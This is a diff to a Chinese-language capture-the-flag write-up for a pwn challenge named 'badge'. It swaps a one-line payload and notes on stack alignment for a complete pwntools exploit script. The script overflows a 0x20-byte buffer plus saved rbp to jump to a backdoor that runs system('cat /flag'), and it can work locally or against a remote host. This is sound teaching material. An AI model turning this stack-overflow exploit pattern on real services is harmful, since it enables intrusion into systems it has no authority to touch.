@@ -92,18 +92,24 @@ $ pwn cyclic -l 0x6161616c6161616b
 
 ## exp
 
-一行就完事了：
-
 ```python
-payload = b'A' * 40 + p64(0x401176)
+#!/usr/bin/env python3
+import sys
+
+from pwn import *
+
+context.arch = 'amd64'
+p = remote(sys.argv[1], int(sys.argv[2])) if args.REMOTE else process('./badge')
+
+BACKDOOR = 0x401176        # system("cat /flag") 那段
+OFFSET = 0x20 + 8          # buf[0x20] + saved rbp
+
+p.recvuntil('请输入访客姓名：'.encode())
+p.sendline(b'A' * OFFSET + p64(BACKDOOR))
+
+print(p.recvall(timeout=3).decode(errors='replace'), end='')
+
 ```
-
-完整脚本在 `solve.py`。注意读提示的锚点是 `请输入访客姓名：`，别抄错了。
-
-源码里 `backdoor` 上加了 `force_align_arg_pointer`，不加的话跳过去时 `rsp % 16 == 0`，
-`system` 里的 `movaps` 会崩。下一题自己写 ROP 会再撞上，在链子前面垫个 `ret` 就行。
-地址别照抄，重编译一次就变，自己 `objdump` 取。
-
 ## 跑一下
 
 ```
